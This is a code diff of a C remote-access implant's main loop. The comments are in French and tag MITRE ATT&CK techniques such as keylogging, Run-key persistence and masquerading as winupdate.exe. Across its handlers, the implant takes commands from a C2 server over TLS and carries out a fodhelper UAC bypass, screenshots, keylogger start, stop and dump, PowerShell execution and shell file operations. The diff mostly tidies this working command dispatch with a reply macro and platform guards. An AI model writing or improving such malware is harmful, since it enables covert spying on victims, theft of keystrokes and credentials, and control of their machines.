@@ -57,8 +57,7 @@
  *   T1573.001 — Encrypted Channel (mTLS)
  *   T1056.001 — Input Capture: Keylogging
  *   T1547.001 — Boot or Logon Autostart Execution: Registry Run Keys
- *   T1036.003 — Masquerading:
- * Rename System Utilities (winupdate.exe)
+ *   T1036.003 — Masquerading: Rename System Utilities (winupdate.exe)
  */
 
 #ifdef _WIN32
@@ -67,15 +66,13 @@
 #include <unistd.h> /* sleep (pour tests sur Linux) */
 #endif
 
+#include "../payloads/keylog.h"
 #include "../payloads/masquerade.h"
+#include "../payloads/persist.h"
 #include "../payloads/screenshot.h"
 #include "../payloads/shell.h"
 #include "privesc.h"
 #include "tls.h"
-#ifdef _WIN32
-#include "keylog.h"
-#include "persist.h"
-#endif
 #include <stdio.h>
 #include <stdlib.h>
 #include <string.h>
@@ -100,6 +97,14 @@
 #define BUFFER_SIZE 65536 /* taille max de la sortie d'une commande   */
 #define CMD_SIZE 1024     /* taille max d'une commande reçue du C2    */
 #define RETRY_DELAY 5     /* secondes entre les tentatives de reconnexion */
+
+#define SEND_REPLY(c, buf, len) do {        \
+    (buf)[(len)]     = '\x00';              \
+    (buf)[(len) + 1] = 'E';                 \
+    (buf)[(len) + 2] = 'N';                 \
+    (buf)[(len) + 3] = 'D';                 \
+    tls_send((c), (buf), (len) + 4);        \
+} while (0)
 
 /* ========================= Exécution de commandes ========================= */
 
@@ -263,8 +268,10 @@ int main(void) {
                 char self[MAX_PATH];
                 DWORD slen = GetModuleFileNameA(NULL, self, MAX_PATH);
                 if (slen == 0 || slen >= MAX_PATH) {
-                    const char *e = "[elevate] error — cannot resolve own path\r\n\x00END";
-                    tls_send(c, e, (int)strlen(e) - 3 + 4);
+                    const char *e = "[elevate] error — cannot resolve own path\r\n";
+                    int elen = (int)strlen(e);
+                    memcpy(buf, e, elen);
+                    SEND_REPLY(c, buf, elen);
                     continue;
                 }
                 int rc = privesc_uac_bypass(self);
@@ -273,15 +280,13 @@ int main(void) {
                     out_len = snprintf(buf, BUFFER_SIZE - 4,
                                        "[elevate] success — %s launched as admin\r\n", self);
                 else
-                    out_len = snprintf(buf, BUFFER_SIZE - 4, "[elevate] error (code %d)\r\n", rc);
-                buf[out_len] = '\x00';
-                buf[out_len + 1] = 'E';
-                buf[out_len + 2] = 'N';
-                buf[out_len + 3] = 'D';
-                tls_send(c, buf, out_len + 4);
+                    out_len = snprintf(buf, BUFFER_SIZE - 4, "[elevate] error — code %d\r\n", rc);
+                SEND_REPLY(c, buf, out_len);
 #else
-                const char *e = "[elevate] not supported on this platform\r\n\x00END";
-                tls_send(c, e, (int)strlen(e));
+                const char *e = "[elevate] not supported on this platform\r\n";
+                int elen = (int)strlen(e);
+                memcpy(buf, e, elen);
+                SEND_REPLY(c, buf, elen);
 #endif
                 continue;
             }
@@ -290,6 +295,7 @@ int main(void) {
              * Comme 'elevate' mais avec un chemin spécifié par l'opérateur.
              * Utile pour lancer un autre binaire en admin. */
             if (strncmp(cmd, "privesc ", 8) == 0) {
+#ifdef _WIN32
                 const char *exe = cmd + 8;
                 int rc = privesc_uac_bypass(exe);
                 int out_len;
@@ -313,11 +319,13 @@ int main(void) {
                                        "[privesc] error — fodhelper launch failed "
                                        "(code %d)\r\n",
                                        rc);
-                buf[out_len] = '\x00';
-                buf[out_len + 1] = 'E';
-                buf[out_len + 2] = 'N';
-                buf[out_len + 3] = 'D';
-                tls_send(c, buf, out_len + 4);
+                SEND_REPLY(c, buf, out_len);
+#else
+                const char *msg = "[privesc] not supported on this platform\r\n";
+                int out_len = (int)strlen(msg);
+                memcpy(buf, msg, out_len);
+                SEND_REPLY(c, buf, out_len);
+#endif
                 continue;
             }
 
@@ -335,11 +343,7 @@ int main(void) {
 #endif
                 int out_len = (int)strlen(msg);
                 memcpy(buf, msg, out_len);
-                buf[out_len] = '\x00';
-                buf[out_len + 1] = 'E';
-                buf[out_len + 2] = 'N';
-                buf[out_len + 3] = 'D';
-                tls_send(c, buf, out_len + 4);
+                SEND_REPLY(c, buf, out_len);
                 continue;
             }
 
@@ -354,11 +358,7 @@ int main(void) {
 #endif
                 int out_len = (int)strlen(msg);
                 memcpy(buf, msg, out_len);
-                buf[out_len] = '\x00';
-                buf[out_len + 1] = 'E';
-                buf[out_len + 2] = 'N';
-                buf[out_len + 3] = 'D';
-                tls_send(c, buf, out_len + 4);
+                SEND_REPLY(c, buf, out_len);
                 continue;
             }
 
@@ -372,11 +372,7 @@ int main(void) {
 #endif
                 int out_len = (int)strlen(msg);
                 memcpy(buf, msg, out_len);
-                buf[out_len] = '\x00';
-                buf[out_len + 1] = 'E';
-                buf[out_len + 2] = 'N';
-                buf[out_len + 3] = 'D';
-                tls_send(c, buf, out_len + 4);
+                SEND_REPLY(c, buf, out_len);
                 continue;
             }
 
@@ -400,11 +396,7 @@ int main(void) {
 #endif
                 int out_len = (int)strlen(msg);
                 memcpy(buf, msg, out_len);
-                buf[out_len] = '\x00';
-                buf[out_len + 1] = 'E';
-                buf[out_len + 2] = 'N';
-                buf[out_len + 3] = 'D';
-                tls_send(c, buf, out_len + 4);
+                SEND_REPLY(c, buf, out_len);
                 continue;
             }
 
@@ -419,11 +411,7 @@ int main(void) {
 #endif
                 int out_len = (int)strlen(msg);
                 memcpy(buf, msg, out_len);
-                buf[out_len] = '\x00';
-                buf[out_len + 1] = 'E';
-                buf[out_len + 2] = 'N';
-                buf[out_len + 3] = 'D';
-                tls_send(c, buf, out_len + 4);
+                SEND_REPLY(c, buf, out_len);
                 continue;
             }
 
@@ -438,11 +426,7 @@ int main(void) {
 #endif
                 int out_len = (int)strlen(msg);
                 memcpy(buf, msg, out_len);
-                buf[out_len] = '\x00';
-                buf[out_len + 1] = 'E';
-                buf[out_len + 2] = 'N';
-                buf[out_len + 3] = 'D';
-                tls_send(c, buf, out_len + 4);
+                SEND_REPLY(c, buf, out_len);
                 continue;
             }
 
@@ -451,6 +435,7 @@ int main(void) {
              * renvoie le chemin au C2. Path optionnel : défaut %TEMP%\shot.png. */
             if (strncmp(cmd, "screenshot", 10) == 0 &&
                 (cmd[10] == '\0' || cmd[10] == ' ')) {
+#ifdef _WIN32
                 const char *spath = (cmd[10] == ' ') ? cmd + 11 : NULL;
                 char *out = screenshot_capture(spath);
                 int out_len;
@@ -465,11 +450,13 @@ int main(void) {
                     out_len = snprintf(buf, BUFFER_SIZE - 4,
                                        "[screenshot] error — out of memory\r\n");
                 }
-                buf[out_len] = '\x00';
-                buf[out_len + 1] = 'E';
-                buf[out_len + 2] = 'N';
-                buf[out_len + 3] = 'D';
-                tls_send(c, buf, out_len + 4);
+                SEND_REPLY(c, buf, out_len);
+#else
+                const char *msg = "[screenshot] not supported on this platform\r\n";
+                int out_len = (int)strlen(msg);
+                memcpy(buf, msg, out_len);
+                SEND_REPLY(c, buf, out_len);
+#endif
                 continue;
             }
 
@@ -477,18 +464,14 @@ int main(void) {
             if (strcmp(cmd, "keylog_start") == 0) {
 #ifdef _WIN32
                 const char *msg = (keylog_start() == 0)
-                    ? "[keylogger started]\r\n"
-                    : "[keylogger already running]\r\n";
+                    ? "[keylog] started\r\n"
+                    : "[keylog] already running\r\n";
 #else
-                const char *msg = "[keylogger] not supported on this platform\r\n";
+                const char *msg = "[keylog] not supported on this platform\r\n";
 #endif
                 int out_len = (int)strlen(msg);
                 memcpy(buf, msg, out_len);
-                buf[out_len]     = '\x00';
-                buf[out_len + 1] = 'E';
-                buf[out_len + 2] = 'N';
-                buf[out_len + 3] = 'D';
-                tls_send(c, buf, out_len + 4);
+                SEND_REPLY(c, buf, out_len);
                 continue;
             }
 
@@ -496,18 +479,14 @@ int main(void) {
             if (strcmp(cmd, "keylog_stop") == 0) {
 #ifdef _WIN32
                 const char *msg = (keylog_stop() == 0)
-                    ? "[keylogger stopped]\r\n"
-                    : "[keylogger not running]\r\n";
+                    ? "[keylog] stopped\r\n"
+                    : "[keylog] not running\r\n";
 #else
-                const char *msg = "[keylogger] not supported on this platform\r\n";
+                const char *msg = "[keylog] not supported on this platform\r\n";
 #endif
                 int out_len = (int)strlen(msg);
                 memcpy(buf, msg, out_len);
-                buf[out_len]     = '\x00';
-                buf[out_len + 1] = 'E';
-                buf[out_len + 2] = 'N';
-                buf[out_len + 3] = 'D';
-                tls_send(c, buf, out_len + 4);
+                SEND_REPLY(c, buf, out_len);
                 continue;
             }
 
@@ -518,36 +497,28 @@ int main(void) {
                 char *dump = keylog_dump();
                 if (dump) {
                     out_len = (int)strlen(dump);
-                    if (out_len > BUFFER_SIZE - 4)
-                        out_len = BUFFER_SIZE - 4;
+                    if (out_len > BUFFER_SIZE - 5)
+                        out_len = BUFFER_SIZE - 5;
                     memcpy(buf, dump, out_len);
                     free(dump);
                 } else {
-                    const char *e = "[keylogger] error\r\n";
+                    const char *e = "[keylog] error\r\n";
                     out_len = (int)strlen(e);
                     memcpy(buf, e, out_len);
                 }
 #else
-                const char *msg = "[keylogger] not supported on this platform\r\n";
+                const char *msg = "[keylog] not supported on this platform\r\n";
                 out_len = (int)strlen(msg);
                 memcpy(buf, msg, out_len);
 #endif
-                buf[out_len]     = '\x00';
-                buf[out_len + 1] = 'E';
-                buf[out_len + 2] = 'N';
-                buf[out_len + 3] = 'D';
-                tls_send(c, buf, out_len + 4);
+                SEND_REPLY(c, buf, out_len);
                 continue;
             }
 
             /* ps <commande> — exécution PowerShell (T1059.001) */
             if (strncmp(cmd, "ps ", 3) == 0) {
                 int out_len = exec_ps(cmd + 3, buf, BUFFER_SIZE - 4);
-                buf[out_len] = '\x00';
-                buf[out_len + 1] = 'E';
-                buf[out_len + 2] = 'N';
-                buf[out_len + 3] = 'D';
-                tls_send(c, buf, out_len + 4);
+                SEND_REPLY(c, buf, out_len);
                 continue;
             }
 
@@ -556,6 +527,7 @@ int main(void) {
              * ls, cd, pwd, cat, write, del, mkdir, rmdir, cp, mv,
              * whoami, sysinfo, ps, netstat. Zéro processus créé. */
             if (strncmp(cmd, "sh ", 3) == 0) {
+#ifdef _WIN32
                 char *out = shell_execute(cmd + 3);
                 int out_len;
 
@@ -569,11 +541,13 @@ int main(void) {
                     out_len = snprintf(buf, BUFFER_SIZE - 4,
                                        "[sh] unknown built-in command — try 'sh help'\r\n");
                 }
-                buf[out_len] = '\x00';
-                buf[out_len + 1] = 'E';
-                buf[out_len + 2] = 'N';
-                buf[out_len + 3] = 'D';
-                tls_send(c, buf, out_len + 4);
+                SEND_REPLY(c, buf, out_len);
+#else
+                const char *msg = "[sh] not supported on this platform\r\n";
+                int out_len = (int)strlen(msg);
+                memcpy(buf, msg, out_len);
+                SEND_REPLY(c, buf, out_len);
+#endif
                 continue;
             }
 
